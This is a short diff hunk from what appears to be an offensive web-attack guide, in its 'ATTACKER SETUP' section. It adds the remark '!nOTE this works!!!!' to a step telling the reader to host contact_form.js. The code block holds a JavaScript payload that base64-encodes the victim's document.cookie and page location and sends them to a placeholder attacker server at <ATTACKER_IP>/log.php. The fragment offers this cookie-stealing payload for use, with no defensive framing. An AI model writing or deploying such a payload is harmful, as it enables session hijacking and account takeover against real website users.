@@ -174,7 +174,7 @@ Use a browser extension (e.g., Cookie-Editor) or Firefox DevTools (Storage tab) 
 ```
 
 ### ATTACKER SETUP
-1. Host `contact_form.js` on your server:
+1. Host `contact_form.js` on your server: !nOTE this works!!!!
    ```javascript
    new Image().src = 'http://<ATTACKER_IP>/log.php?data=' + btoa(document.cookie + ' | ' + document.location);
    ```
